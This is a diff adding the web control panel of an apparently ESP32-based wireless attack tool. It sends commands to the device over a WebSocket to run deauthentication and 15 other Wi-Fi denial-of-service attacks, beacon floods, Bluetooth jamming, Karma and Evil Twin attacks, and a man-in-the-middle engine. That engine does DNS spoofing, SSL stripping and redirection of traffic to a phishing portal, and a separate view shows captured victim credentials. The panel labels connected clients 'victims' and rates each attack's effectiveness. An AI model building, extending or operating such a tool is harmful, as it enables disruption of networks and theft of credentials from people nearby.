+                    <button onclick="startKarmaScan()">SCAN PROBES</button>
+                    <button class="secondary" onclick="stopKarmaScan()">STOP SCAN</button>
+                </div>
+            </div>
+
+            <div class="card" style="padding:0; overflow-x:auto;">
+                <div style="padding:15px; border-bottom:1px solid #333; font-weight:bold; color:var(--accent);">
+                    DETECTED PROBES
+                </div>
+                <table class="wifi-table">
+                    <thead>
+                        <tr>
+                            <th>Victim MAC</th>
+                            <th>Target SSID</th>
+                            <th>RSSI</th>
+                            <th>CH</th>
+                            <th>Action</th>
+                        </tr>
+                    </thead>
+                    <tbody id="karma-scan-body">
+                        <tr>
+                            <td colspan="5" style="text-align:center; padding: 20px; color:#666;">
+                                Click 'SCAN PROBES' to start listening...
+                            </td>
+                        </tr>
+                    </tbody>
+                </table>
+            </div>
+        </div>
+
+        <div id="view-deauth" class="view-container">
+            <h2>Deauthentication Attack</h2>
+
+            <div class="card">
+                <label>TARGET MODE</label>
+                <select id="deauth-mode" onchange="updateDeauthUI()">
+                    <option value="single">Single Target (Selected SSID)</option>
+                    <option value="broadcast">All Networks (Broadcast/Hopping)</option>
+                </select>
+
+                <div id="deauth-info-box"
+                    style="margin-top: 15px; margin-bottom: 20px; border: 1px dashed var(--danger); padding: 15px; border-radius: 4px; background:rgba(255, 82, 82, 0.05);">
+                    <label style="margin-top:0; color:var(--danger);">CURRENT TARGET</label>
+                    <div style="font-size: 1.3rem; font-weight:bold; color:white;" id="deauth-target-ssid">No Target
+                        Selected</div>
+                    <div style="font-family:monospace; color: #888;" id="deauth-target-bssid">--:--:--:--:--:--</div>
+                    <div style="font-size: 0.8rem; color: #666; margin-top:5px;">CHANNEL: <span
+                            id="deauth-target-ch">--</span></div>
+                </div>
+
+                <div>
+                    <label>ATTACK TYPE</label>
+                    <select id="deauth-frame-type" onchange="updateAttackTypeDesc()">
+                        <option value="0" selected>Deauthentication frame</option>
+                        <option value="1">Disassociation frame</option>
+                        <option value="2">Broadcast deauth/disassoc</option>
+                        <option value="3">Authentication flood</option>
+                        <option value="4">Association/Reassociation flood</option>
+                        <option value="5">CSA spoofing</option>
+                        <option value="6">EAPOL-Logoff spoofing</option>
+                        <option value="7">EAPOL-Start spam</option>
+                        <option value="8">EAP Failure injection</option>
+                        <option value="9">EAP Identity request spam / EAP rounds abuse</option>
+                        <option value="10">4-Way Handshake disruption</option>
+                        <option value="11">WPA3 SAE flood</option>
+                        <option value="12">PMF/802.11w downgrade pressure</option>
+                        <option value="13">NAV/RTS/CTS abuse</option>
+                        <option value="14">Beacon manipulation</option>
+                        <option value="15">Beacon flood attack</option>
+                    </select>
+
+                    <div id="attack-meta" style="margin-top: 15px;"></div>
+
+                    <div id="attack-desc"
+                        style="margin-top: 10px; padding: 10px; background: #121212; border-left: 3px solid var(--accent); color: #aaa; font-size: 0.85rem; font-style: italic; min-height: 40px;">
+                    </div>
+                </div>
+
+                <p style="font-size: 0.8rem; color: #666; margin-top: 20px;">
+                    <strong style="color:var(--danger)">WARNING:</strong>
+                    <span id="deauth-warning-text">This will disconnect clients from the selected Access Point.</span>
+                </p>
+
+                <div class="btn-group">
+                    <button class="danger" onclick="startDeauth()">START ATTACK</button>
+                    <button class="secondary" onclick="stopDeauth()">STOP</button>
+                </div>
+            </div>
+
+            <div class="terminal-panel"
+                style="position: relative; height: 100px; margin-top:20px; border: 1px solid #333; box-shadow:none;">
+                <div class="log-entry"><span class="log-time">INFO</span> Select 'All Networks' or pick a target from
+                    Scanner.</div>
+            </div>
+        </div>
+
+        <div id="view-flood" class="view-container">
+            <h2>Wifi Flood Attack</h2>
+            <div class="card">
+                <label>Flood SSIDs (one per line)</label>
+                <textarea id="flood-ssids-input"
+                    style="height: 250px; background: #121212; color: #0f0; font-family: monospace; padding: 10px; border: 1px solid #333;"
+                    placeholder="Free WiFi
+Join Us
+FBI Surveillance
+Virus Laboratory">Free WiFi
+Starbucks
+FBI Surveillance Van
+Verizon_Free
+Drop it like it's Hotspot
+Never Gonna Give You Up
+Connect and Die
+Hidden Network
+TP-Link_Guest
+Netgear_Free
+Airport_WiFi
+Public_Access
+Virus_Laboratory
+Area_51_Research
+Nuclear_Silo_Control
+Get_Off_My_Lawn
+Tesla_Autopilot_Service
+NASA_Sat_Control
+Pentagon_Guest
+Unknown_Device</textarea>
+                <p style="font-size: 0.8rem; color: #888; margin-top: 15px;">
+                    <strong style="color:var(--accent)">PRO TIP:</strong> The ESP32 will generate a random MAC address
+                    for each name in the list and rotate across channels 1-13.
+                    Maximum 64 names allowed.
+                </p>
+                <div class="btn-group">
+                    <button class="danger" onclick="startFlood()">START WIFI FLOOD</button>
+                    <button class="secondary" onclick="stopFlood()">STOP</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- BLUETOOTH VIEW -->
+        <div id="view-bt" class="view-container">
+            <h2>Bluetooth Jammer & Scanner</h2>
+            <div class="card">
+                <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px;">
+                    <h3>Status: <span id="bt-status" style="color: #666;">READY</span></h3>
+                    <button class="primary" id="btn-bt-scan" onclick="startBtScan()">SCAN DEVICES</button>
+                </div>
+
+                <div class="attack-controls" style="display: grid; grid-template-columns: 1fr 1fr; gap: 20px;">
+                    <div class="card" style="background: rgba(40,167,69,0.05); border: 1px dashed #28a745;">
+                        <label>BLE ADVERTISING FLOOD</label>
+                        <p style="font-size: 0.8rem; color: #888;">Flood nearby BLE devices with fake advertising
+                            packets. Effectively jams connection attempts.</p>
+                        <button onclick="startBtAttack(1)" style="background:#28a745; margin-top:10px;">LAUNCH BLE
+                            JAM</button>
+                    </div>
+                    <div class="card" style="background: rgba(255,171,64,0.05); border: 1px dashed #ffab40;">
+                        <label>MUSIC DISRUPTOR</label>
+                        <p style="font-size: 0.8rem; color: #888;">Flood Classic BT Inquiry to saturate hopping
+                            channels. Impacts music/audio streams.</p>
+                        <button onclick="startBtAttack(2)" style="background:#ffab40; margin-top:10px;">LAUNCH
+                            DISRUPTION</button>
+                    </div>
+                </div>
+
+                <button class="secondary" onclick="stopBtAttack()" style="width:100%; margin-top:15px;" id="btn-bt-stop"
+                    disabled>STOP ALL BT ATTACKS</button>
+
+                <div style="margin-top: 30px;">
+                    <div class="section-title">Nearby Devices Captured</div>
+                    <div class="table-container">
+                        <table class="target-table">
+                            <thead>
+                                <tr>
+                                    <th>MAC ADDRESS</th>
+                                    <th>NAME</th>
+                                    <th>RSSI</th>
+                                    <th>TYPE</th>
+                                    <th>ACTION</th>
+                                </tr>
+                            </thead>
+                            <tbody id="bt-devices-body">
+                                <tr>
+                                    <td colspan="5" style="text-align:center; color:#666; padding:20px;">Discovery
+                                        inactive. Click SCAN.</td>
+                                </tr>
+                            </tbody>
+                        </table>
+                    </div>
+                </div>
+            </div>
+
+            <!-- VIEW: MITM ATTACK -->
+            <div id="view-mitm" class="view-container">
+                <div class="card">
+                    <div style="display: flex; justify-content: space-between; align-items: center;">
+                        <h3>MITM Engine Dashboard</h3>
+                        <div id="mitm-engine-status" class="impact-badge impact-medium">MONITORING</div>
+                    </div>
+                    <p style="color: #666; font-size: 0.9rem; margin-bottom: 20px; margin-top: 5px;">
+                        Man-in-the-Middle state: All traffic on the Evil Twin interface is being intercepted and logged.
+                    </p>
+
+                    <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 20px;">
+                        <!-- STATS CARD -->
+                        <div class="stat-card"
+                            style="border-color: var(--accent); background: rgba(0, 230, 118, 0.05);">
+                            <div class="stat-label">SPOOFING STATUS</div>
+                            <div class="stat-value" id="mitm-target-ssid" style="color: var(--accent);">--</div>
+                            <div class="stat-meta" id="mitm-target-status">Check Evil Twin Attack</div>
+                        </div>
+                        <div class="stat-card">
+                            <div class="stat-label">ACTIVE VICTIMS</div>
+                            <div class="stat-value" id="mitm-clients-count">0</div>
+                            <div class="stat-meta">Tracking connected STAs</div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- MITM OPTIONS -->
+                <div class="card" style="margin-top: 25px;">
+                    <h3>MITM Interception Controls</h3>
+                    <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 20px; margin-top: 15px;">
+                        <div class="input-group">
+                            <label>DNS Spoofing Target</label>
+                            <select id="mitm-dns-mode"
+                                style="background:#121212; color:#eee; padding:8px; border:1px solid #333; width:100%;">
+                                <option value="all">Respond to ALL Queries (Redirect to Me)</option>
+                                <option value="specific">Selective (Only Specified Domains)</option>
+                            </select>
+                        </div>
+                        <div class="input-group">
+                            <label>SSL Strip Strategy (Experimental)</label>
+                            <select id="mitm-ssl-mode"
+                                style="background:#121212; color:#eee; padding:8px; border:1px solid #333; width:100%;">
+                                <option value="off">None (HTTPS Bypass)</option>
+                                <option value="on">Force Downgrade to HTTP</option>
+                            </select>
+                        </div>
+                        <div class="input-group" style="grid-column: span 2;">
+                            <label>Phishing Redirect Rule</label>
+                            <div
+                                style="display:flex; align-items:center; gap:10px; margin-top:5px; background: rgba(255,82,82,0.1); padding:10px; border-radius:4px; border:1px solid rgba(255,82,82,0.2);">
+                                <input type="checkbox" id="mitm-force-phish" checked>
+                                <span style="font-size:0.85rem; color:var(--danger); font-weight:bold;">REDIRECT ALL
+                                    HTTP TRAFFIC TO CAPTIVE PORTAL</span>
+                            </div>
+                        </div>
+                    </div>
+                    <div class="input-group" style="margin-top: 20px;">
+                        <label>DNS Search Patterns (One per line)</label>
+                        <textarea id="mitm-dns-patterns"
+                            style="height: 100px; background: #121212; color: #0f0; padding: 10px; border: 1px solid #333;"
+                            placeholder="*.google.com, *.facebook.com"></textarea>
+                    </div>
+                    <div style="margin-top:20px; text-align:right; font-size:0.7rem; color: #444; font-weight:bold;">
+                        MITM CORE ENGINE <span style="color:var(--danger)">MADE BY TALHA</span>
+                    </div>
+                </div>
+
+                <!-- CLIENTS TABLE -->
+                <div class="card" style="margin-top: 25px;">
+                    <h3>Connected Victims</h3>
+                    <div style="overflow-x: auto;">
+                        <table style="width: 100%; border-collapse: collapse; margin-top: 15px;">
+                            <thead style="border-bottom: 1px solid #333;">
+                                <tr>
+                                    <th style="text-align: left; padding: 10px; font-size: 0.8rem; color: #666;">IP
+                                        ADDRESS</th>
+                                    <th style="text-align: left; padding: 10px; font-size: 0.8rem; color: #666;">LAST
+                                        HOSTNAME / ACTIVITY</th>
+                                    <th style="text-align: left; padding: 10px; font-size: 0.8rem; color: #666;">LAST
+                                        SEEN</th>
+                                    <th style="text-align: right; padding: 10px; font-size: 0.8rem; color: #666;">ACTION
+                                    </th>
+                                </tr>
+                            </thead>
+                            <tbody id="mitm-clients-body">
+                                <tr>
+                                    <td colspan="4" style="text-align: center; color: #444; padding: 20px;">No clients
+                                        connected to the Hotspot</td>
+                                </tr>
+                            </tbody>
+                        </table>
+                    </div>
+                </div>
+
+                <!-- TRAFFIC LOG -->
+                <div class="card" style="margin-top: 25px;">
+                    <div style="display: flex; justify-content: space-between; align-items: center;">
+                        <h3>Live Traffic & DNS Intercept</h3>
+                        <div style="display: flex; gap: 10px;">
+                            <button class="secondary" style="padding: 5px 15px; font-size: 0.75rem;"
+                                onclick="updateMitmData()">REFRESH</button>
+                            <button class="danger" style="padding: 5px 15px; font-size: 0.75rem;"
+                                onclick="clearMitmLogs()">CLEAR</button>
+                        </div>
+                    </div>
+                    <div id="mitm-traffic-container"
+                        style="height: 400px; overflow-y: auto; background: #0a0a0a; border: 1px solid #222; border-radius: 8px; margin-top: 15px; padding: 10px; font-family: 'Roboto Mono', monospace; font-size: 0.85rem; line-height: 1.6;">
+                        <div style="color: #444; text-align: center; margin-top: 180px;">Monitoring airwaves... waiting
+                            for victims to browse.</div>
+                    </div>
+                </div>
+            </div>
+
+            <div id="view-passwords" class="view-container">
+                <h2>Captured Credentials</h2>
+                <div class="card">
+                    <textarea id="passwords-textarea" readonly
+                        style="height: 350px; background-color: #000; color:#0f0; border:none;"></textarea>
+                    <div class="btn-group">
+                        <button onclick="fetchPasswords()">REFRESH</button>
+                        <button class="secondary"
+                            onclick="document.getElementById('passwords-textarea').value=''">CLEAR</button>
+                    </div>
+                </div>
+            </div>
+
+            <div id="view-settings" class="view-container">
+                <h2>Configuration</h2>
+                <div class="card">
+                    <form id="hotspot-form" onsubmit="handleSettings(event)">
+                        <label>Management AP SSID</label>
+                        <input type="text" id="ssid" name="ssid">
+                        <label>Password</label>
+                        <input type="text" id="password" name="password">
+                        <label>Channel</label>
+                        <input type="number" id="channel" name="channel" min="1" max="13">
+                        <div class="btn-group">
+                            <button type="submit">SAVE & REBOOT</button>
+                        </div>
+                    </form>
+                </div>
+            </div>
+
+            <div class="terminal-panel" id="terminal">
+                <div class="log-entry"><span class="log-time">[SYSTEM]</span> <span class="log-info">Ready.</span></div>
+            </div>
+        </div>
+
+        <script>
+            // ==========================================
+            // CONFIGURAZIONE & COSTANTI
+            // ==========================================
+            const WS_URL = `ws://192.168.4.1/ws`;
+
+            const CMD = {
+                GET_STATUS: 0,
+                SET_AP_SETTINGS: 1,
+                GET_AP_SETTINGS: 2,
+                WIFI_SCAN: 3,
+                START_EVILTWIN: 4,
+                STOP_EVILTWIN: 5,
+                GET_EVILTWIN_TARGET: 6,
+                CHECK_INPUT_PASSWORD: 7,
+                GET_PASSWORDS: 8,
+                KARMA_ATTACK_SCAN: 9,
+                GET_KARMA_PROBES: 10,
+                KARMA_ATTACK_START: 11,
+                START_DEAUTHER: 12,
+                STOP_DEAUTHER: 13,
+                START_RAW_SNIFFER: 14,
+                STOP_RAW_SNIFFER: 15,
+                GET_MITM_DATA: 16,
+                CLEAR_MITM_LOGS: 17,
+                SET_MITM_CONFIG: 18,
+                START_BEACON_FLOOD: 19,
+                STOP_BEACON_FLOOD: 20,
+                SET_BEACON_FLOOD_SSIDS: 21,
+                BT_SCAN: 22,
+                BT_SCAN_RESULTS: 23,
+                BT_ATTACK_START: 24,
+                BT_ATTACK_STOP: 25
+            };
+
+            // Stato globale
+            let ws = null;
+            let reqIdCounter = 0;
+            let pendingRequests = new Map();
+            let isConnected = false;
+            let statusInterval = null;
+            let mitmInterval = null;
+            let currentTarget = null;
+            let karmaInterval = null;
+
+            // Packet sniffer
+            let snifferActive = false;
+            let isSnifferPaused = false;
+            let totalPacketsRx = 0;
+            let displayedPackets = 0;
+            const SUBTYPES = {
+                1: [ // MANAGEMENT (Enum libwifi_mgmt_subtypes) -> val = enum << 4
+                    { name: "All Management", val: 0xFFFF },
+                    { name: "Assoc Req (0)", val: 0x00 },          // SUBTYPE_ASSOC_REQ
+                    { name: "Assoc Resp (1)", val: 0x10 },         // SUBTYPE_ASSOC_RESP
+                    { name: "Reassoc Req (2)", val: 0x20 },        // SUBTYPE_REASSOC_REQ
+                    { name: "Reassoc Resp (3)", val: 0x30 },       // SUBTYPE_REASSOC_RESP
+                    { name: "Probe Req (4)", val: 0x40 },          // SUBTYPE_PROBE_REQ
+                    { name: "Probe Resp (5)", val: 0x50 },         // SUBTYPE_PROBE_RESP
+                    { name: "Timing Adv (6)", val: 0x60 },         // SUBTYPE_TIME_ADV
+                    { name: "Beacon (8)", val: 0x80 },             // SUBTYPE_BEACON
+                    { name: "ATIM (9)", val: 0x90 },               // SUBTYPE_ATIM
+                    { name: "Disassoc (10)", val: 0xA0 },          // SUBTYPE_DISASSOC
+                    { name: "Auth (11)", val: 0xB0 },              // SUBTYPE_AUTH
+                    { name: "Deauth (12)", val: 0xC0 },            // SUBTYPE_DEAUTH
+                    { name: "Action (13)", val: 0xD0 },            // SUBTYPE_ACTION
+                    { name: "Action No Ack (14)", val: 0xE0 }      // SUBTYPE_ACTION_NOACK
+                ],
+                2: [ // CONTROL (Mappatura su Filtri Hardware ESP32)
+                    { name: "All Control", val: 0xFFFFFFFF },
+                    { name: "RTS (11)", val: (1 << 27) },            // SUBTYPE_RTS
+                    { name: "CTS (12)", val: (1 << 28) },            // SUBTYPE_CTS
+                    { name: "ACK (13)", val: (1 << 29) },            // SUBTYPE_ACK
+                    { name: "Block Ack Req (8)", val: (1 << 24) },   // SUBTYPE_BLOCK_ACK_REQ
+                    { name: "Block Ack (9)", val: (1 << 25) },       // SUBTYPE_BLOCK_ACK
+                    { name: "PS-Poll (10)", val: (1 << 26) },        // SUBTYPE_PS_POLL
+                    { name: "CF-End (14)", val: (1 << 30) },         // SUBTYPE_CF_END
+                    { name: "CF-End+Ack (15)", val: (1 << 31) },     // SUBTYPE_CF_END_CF_ACK
+                    { name: "Wrapper (7)", val: (1 << 23) }          // SUBTYPE_WRAPPER
+                ],
+                3: [ // DATA (Enum libwifi_data_subtypes) -> val = enum << 4
+                    { name: "All Data", val: 0xFFFF },
+                    { name: "Data (0)", val: 0x00 },               // SUBTYPE_DATA
+                    { name: "Data Null (4)", val: 0x40 },          // SUBTYPE_DATA_NULL
+                    { name: "QoS Data (8)", val: 0x80 },           // SUBTYPE_DATA_QOS_DATA
+                    { name: "QoS Data CF-Ack (9)", val: 0x90 },    // SUBTYPE_DATA_QOS_DATA_CF_ACK
+                    { name: "QoS Data CF-Poll (10)", val: 0xA0 },  // SUBTYPE_DATA_QOS_DATA_CF_POLL
+                    { name: "QoS Data CF-Ack+Poll (11)", val: 0xB0 }, // SUBTYPE_DATA_QOS_DATA_CF_ACK_CF_POLL
+                    { name: "QoS Null (12)", val: 0xC0 },          // SUBTYPE_DATA_QOS_NULL
+                    { name: "QoS CF-Poll (14)", val: 0xE0 },       // SUBTYPE_DATA_QOS_CF_POLL
+                    { name: "QoS CF-Ack+Poll (15)", val: 0xF0 }    // SUBTYPE_DATA_QOS_CF_ACK_CF_POLL
+                ]
+            };
+
+            // ==========================================
+            // LOGGER & UI UTILS
+            // ==========================================
+            function log(msg, type = 'info') {
+                const term = document.getElementById('terminal');
+                const entry = document.createElement('div');
+                entry.className = 'log-entry';
+
+                // Mappa i livelli del C alle classi CSS
+                let colorClass = 'log-info';
+                if (type === 'error') colorClass = 'log-error';
+                else if (type === 'success') colorClass = 'log-success';
+                else if (type === 'warning') colorClass = 'log-warning';
+
+                const time = new Date().toLocaleTimeString().split(' ')[0];
+                entry.innerHTML = `<span class="log-time">[${time}]</span> <span class="${colorClass}">${msg}</span>`;
+
+                term.appendChild(entry);
+                if (term.scrollHeight - term.scrollTop <= term.clientHeight + 50) {
+                    term.scrollTop = term.scrollHeight;
+                }
+            }
+
+            function showToast(msg) {
+                const t = document.getElementById('toast');
+                t.innerText = msg;
+                t.classList.add('show');
+                setTimeout(() => t.classList.remove('show'), 3000);
+            }
+
+            function toggleSidebar() {
+                document.getElementById('sidebar').classList.toggle('open');
+            }
+
+            function showView(viewId, menuItem) {
+                document.querySelectorAll('.view-container').forEach(el => el.classList.remove('active'));
+                document.getElementById(viewId).classList.add('active');
+                document.querySelectorAll('.menu-item').forEach(el => el.classList.remove('active'));
+                menuItem.classList.add('active');
+                document.getElementById('page-title').innerText = menuItem.innerText.trim();
+
+                if (window.innerWidth <= 768) document.getElementById('sidebar').classList.remove('open');
+                if (viewId === 'view-settings') loadApSettings();
+                if (viewId === 'view-passwords') fetchPasswords();
+                if (viewId === 'view-deauth') updateDeauthUI();
+                if (viewId !== 'view-karma' && karmaInterval) {
+                    clearInterval(karmaInterval);
+                    karmaInterval = null;
+                }
+                if (viewId === 'view-mitm') {
+                    updateMitmData();
+                    mitmInterval = setInterval(updateMitmData, 3000);
+                } else if (mitmInterval) {
+                    clearInterval(mitmInterval);
+                    mitmInterval = null;
+                }
+            }
+
+            function updateAttackTypeDesc() {
+                const type = document.getElementById('deauth-frame-type').value;
+                const descEl = document.getElementById('attack-desc');
+                const metaEl = document.getElementById('attack-meta');
+
+                // Configurazione dati attacchi
+                const attackData = {
+                    "0": { // Deauth
+                        level: "LOW / MEDIUM",
+                        cls: "impact-medium",
+                        desc: "Sends <b>802.11 Deauthentication</b> frames. Effective on legacy networks. Completely blocked by WPA3/PMF."
+                    },
+                    "1": { // Disassoc
+                        level: "LOW / MEDIUM",
+                        cls: "impact-medium",
+                        desc: "Sends <b>802.11 Disassociation</b> frames. Forces re-association. Blocked by PMF."
+                    },
+                    "2": { // Broadcast
+                        level: "HIGH",
+                        cls: "impact-high",
+                        desc: "Uses <b>broadcast</b> deauth frames. Can disrupt entire non-PMF networks instantly. Extremely noisy."
+                    },
+                    "3": { // Auth Flood
+                        level: "MEDIUM",
+                        cls: "impact-medium",
+                        desc: "<b>Authentication flood</b>: Overwhelms AP state tables. Can freeze cheap routers, but modern APs limit this."
+                    },
+                    "4": { // Assoc Flood
+                        level: "HIGH",
+                        cls: "impact-high",
+                        desc: "<b>Association flood</b>: Consumes AP memory/clients slots. effective DoS against consumer routers."
+                    },
+                    "5": { // CSA Spoofing
+                        level: "CRITICAL",
+                        cls: "impact-critical",
+                        desc: "<b>CSA Spoofing</b>: Forces clients to switch channel immediately. Causes instant drops even on some PMF networks."
+                    },
+                    "6": { // EAPOL Logoff
+                        level: "LOW",
+                        cls: "impact-low",
+                        desc: "<b>EAPOL-Logoff</b>: Specific to WPA-Enterprise. Only works on implementations that don't validate frame state."
+                    },
+                    "7": { // EAPOL Start
+                        level: "MEDIUM",
+                        cls: "impact-medium",
+                        desc: "<b>EAPOL-Start Spam</b>: Stresses the AP CPU by initiating many fake handshake sessions."
+                    },
+                    "8": { // EAP Failure
+                        level: "MEDIUM",
+                        cls: "impact-medium",
+                        desc: "<b>EAP Failure</b>: Can abort authentication process mid-way. Effective during connection phase."
+                    },
+                    "9": { // EAP ID
+                        level: "LOW",
+                        cls: "impact-low",
+                        desc: "<b>EAP Identity Spam</b>: Minor annoyance, keeps client/AP busy answering identity requests."
+                    },
+                    "10": { // Handshake
+                        level: "LOW",
+                        cls: "impact-low",
+                        desc: "<b>Handshake Disruption</b>: Surgical denial of service. Prevents clients from completing the 4-Way Handshake."
+                    },
+                    "11": { // WPA3 SAE
+                        level: "LOW",
+                        cls: "impact-low",
+                        desc: "<b>WPA3 SAE Flood</b>: Cryptographic DoS. Exhausts AP CPU by forcing heavy math calculations. Deadly for WPA3 APs."
+                    },
+                    "12": { // PMF Downgrade
+                        level: "LOW",
+                        cls: "impact-low",
+                        desc: "<b>PMF Downgrade</b>: Attempts to force legacy mode. Low success rate on modern configured networks."
+                    },
+                    "13": { // NAV Abuse
+                        level: "HIGH",
+                        cls: "impact-high",
+                        desc: "<b>NAV Abuse (Broadcast)</b>: Jams the network logically by reserving airtime (32ms). Virtual jamming."
+                    },
+                    "14": { // Beacon Manip
+                        level: "CRITICAL / DEADLY",
+                        cls: "impact-critical",
+                        desc: "<b>Beacon Regulatory Abuse</b>: Exploits 802.11h/Compliance. Forces clients to drop power or switch channel. <br><b>Bypasses PMF. Highly Effective.</b>"
+                    },
+                    "15": { // Beacon Flood
+                        level: "EXTREMELY NOISY",
+                        cls: "impact-critical",
+                        desc: "<b>Beacon Flood</b>: Generates dozens of fake Wi-Fi networks with random names. Saturates the WiFi list of all nearby devices. <br><b>Area-wide disruption.</b>"
+                    }
+                };
+
+                const data = attackData[type] || { level: "UNKNOWN", cls: "impact-low", desc: "Select an attack." };
+
+                // Update Badge
+                metaEl.innerHTML = `<span class="impact-badge ${data.cls}">EFFECTIVENESS: ${data.level}</span>`;
+
+                // Update Description
+                descEl.innerHTML = data.desc;
+
+                // Cambia il colore del bordo del box descrizione in base alla pericolosità
+                const borderColors = {
+                    "impact-low": "#adb5bd",
+                    "impact-medium": "#ffab40",
+                    "impact-high": "#ff5252",
+                    "impact-critical": "#ff0000"
+                };
+                descEl.style.borderLeftColor = borderColors[data.cls];
+            }
+
+            function formatBigNumber(num) {
+                if (num >= 1000000) return (num / 1000000).toFixed(2) + 'M';
+                if (num >= 1000) return (num / 1000).toFixed(1) + 'k';
+                return num.toString();
+            }
+
+            //Sniffer Functions
+            function handlePacket(pkt) {
+                // Risparmia CPU se la vista non è attiva
+                if (!document.getElementById('view-sniffer').classList.contains('active')) return;
+
+                totalPacketsRx++;
+
+                // Se in pausa, aggiorna solo i contatori ma non la tabella DOM
+                if (isSnifferPaused) {
+                    updateCounters();
+                    return;
+                }
+
+                // --- FILTRI BROWSER (DISPLAY) ---
+                // 1. RSSI Minimo
+                const minRssi = parseInt(document.getElementById('disp-filter-rssi').value) || -100;
+                if (pkt.rssi < minRssi) { updateCounters(); return; }
+
+                // 2. Source MAC (parziale)
+                const fSrc = document.getElementById('disp-filter-src').value.trim().toUpperCase();
+                if (fSrc && !pkt.src.includes(fSrc)) { updateCounters(); return; }
+
+                // 3. Destination MAC (parziale)
+                const fDst = document.getElementById('disp-filter-dst').value.trim().toUpperCase();
+                if (fDst && !pkt.dst.includes(fDst)) { updateCounters(); return; }
+
+                // 4. SSID / Info Text
+                const fSsid = document.getElementById('disp-filter-ssid').value.trim().toUpperCase();
+                if (fSsid && !pkt.info.toUpperCase().includes(fSsid)) { updateCounters(); return; }
+
+                // --- RENDERING TABELLA ---
+                displayedPackets++;
+                const tbody = document.getElementById('sniffer-body');
+                const row = document.createElement('tr');
+
+                // Logica Colori
+                let color = "#bbb";
+                let bgColor = "transparent";
+                let fontWeight = "normal";
+
+                if (pkt.type_str === "MGMT") {
+                    if (pkt.subtype_str.includes("BEACON")) color = "#a380ff";
+                    else if (pkt.subtype_str.includes("PROBE")) color = "#ff80ea";
+                    else color = "#e0c0ff";
+                }
+                else if (pkt.type_str === "DATA") {
+                    color = "#80b3ff";
+                }
+                else if (pkt.type_str === "EAPOL") {
+                    color = "#ffd700";
+                    bgColor = "rgba(255, 215, 0, 0.1)";
+                    fontWeight = "bold";
+                }
+                else if (pkt.type_str === "CTRL") {
+                    color = "#888";
+                }
+
+                row.style.color = color;
+                row.style.backgroundColor = bgColor;
+                row.style.fontWeight = fontWeight;
+
+                let rssiColor = pkt.rssi > -60 ? "#0f0" : (pkt.rssi > -80 ? "#ff0" : "#f00");
+
+                // --- QUI C'È LA MODIFICA PER LE 2 COLONNE ---
+                row.innerHTML = `
+                <td style="color:#fff">${pkt.ch}</td>
+                <td style="color:${rssiColor}">${pkt.rssi}</td>
+                
+                <td style="font-size:0.75rem; font-weight:bold; opacity:0.7;">${pkt.type_str}</td>
+                
+                <td><span style="border:1px solid ${color}; padding:1px 4px; border-radius:3px; font-size:0.7rem;">${pkt.subtype_str}</span></td>
+                
+                <td>${pkt.src}</td>
+                <td>${pkt.dst}</td>
+                <td style="color:#aaa;">${pkt.len}</td>
+                <td style="font-size:0.75rem; white-space:nowrap;">${pkt.info}</td>
+            `;
+
+                tbody.insertBefore(row, tbody.firstChild);
+
+                if (tbody.children.length > 200) {
+                    tbody.removeChild(tbody.lastChild);
+                }
+
+                updateCounters();
+            }
+
+            function populateChannels() {
+                const sel = document.getElementById('sniff-chan');
+                if (!sel) return;
+                sel.innerHTML = "";
+
+                // 2.4 GHz Channels
+                let grp24 = document.createElement('optgroup');
+                grp24.label = "2.4 GHz";
+                for (let i = 1; i <= 14; i++) {
+                    let opt = document.createElement('option');
+                    opt.value = i;
+                    opt.innerText = "CH " + i;
+                    grp24.appendChild(opt);
+                }
+                sel.appendChild(grp24);
+
+                // 5 GHz Channels (Common ones)
+                let grp5 = document.createElement('optgroup');
+                grp5.label = "5 GHz";
+                const ch5 = [36, 40, 44, 48, 52, 56, 60, 64, 100, 104, 108, 112, 116, 120, 124, 128, 132, 136, 140, 144, 149, 153, 157, 161, 165];
+                ch5.forEach(c => {
+                    let opt = document.createElement('option');
+                    opt.value = c;
+                    opt.innerText = "CH " + c;
+                    grp5.appendChild(opt);
+                });
+                sel.appendChild(grp5);
+            }
+
+            function togglePause() {
+                isSnifferPaused = !isSnifferPaused;
+                const btn = document.getElementById('btn-sniff-pause');
+                if (isSnifferPaused) {
+                    btn.innerText = "RESUME VIEW";
+                    btn.style.border = "1px solid var(--accent)";
+                    btn.style.color = "var(--accent)";
+                } else {
+                    btn.innerText = "PAUSE VIEW";
+                    btn.style.border = "1px solid #444";
+                    btn.style.color = "white";
+                }
+            }
+
+            function clearSnifferTable() {
+                document.getElementById('sniffer-body').innerHTML = "";
+                totalPacketsRx = 0;
+                displayedPackets = 0;
+                updateCounters();
+            }
+
+            function updateCounters() {
+                const totEl = document.getElementById('pkt-total-count');
+                const dispEl = document.getElementById('pkt-display-count');
+                if (totEl) totEl.innerText = totalPacketsRx;
+                if (dispEl) dispEl.innerText = displayedPackets;
+            }
+
+            function updateSubtypes() {
+                const type = document.getElementById('sniff-type').value;
+                const subSel = document.getElementById('sniff-subtype');
+                subSel.innerHTML = "";
+                subSel.disabled = false;
+
+                if (type == "0") {
+                    let opt = document.createElement('option');
+                    opt.value = 0; opt.innerText = "All Subtypes";
+                    subSel.appendChild(opt);
+                    subSel.disabled = true;
+                    return;
+                }
+
+                if (SUBTYPES[type]) {
+                    SUBTYPES[type].forEach(st => {
+                        let opt = document.createElement('option');
+                        opt.value = st.val;
+                        opt.innerText = st.name;
+                        subSel.appendChild(opt);
+                    });
+                }
+            }
+
+            // ==========================================
+            // WEBSOCKET ENGINE (IL CUORE DEL SISTEMA)
+            // ==========================================
+            function connectWS() {
+                log("Connecting to WebSocket...", "info");
+                ws = new WebSocket(WS_URL);
+
+                ws.onopen = () => {
+                    isConnected = true;
+                    log("WebSocket Connected!", "info");
+                    showToast("System Online");
+                    if (statusInterval) clearInterval(statusInterval);
+                    document.querySelector('.top-bar').style.borderBottom = "1px solid var(--border)";
+                    statusInterval = setInterval(requestSystemStatus, 2000);
+                };
+
+                ws.onclose = () => {
+                    isConnected = false;
+                    log("Connection lost (Channel Switch?). Reconnecting WiFi...", "error");
+                    showToast("Connection Lost - Check WiFi");
+                    document.querySelector('.top-bar').style.borderBottom = "2px solid var(--danger)";
+                    setTimeout(connectWS, 3000);
+                };
+
+                ws.onerror = (err) => {
+                    console.error("WS Error:", err);
+                    ws.close();
+                };
+
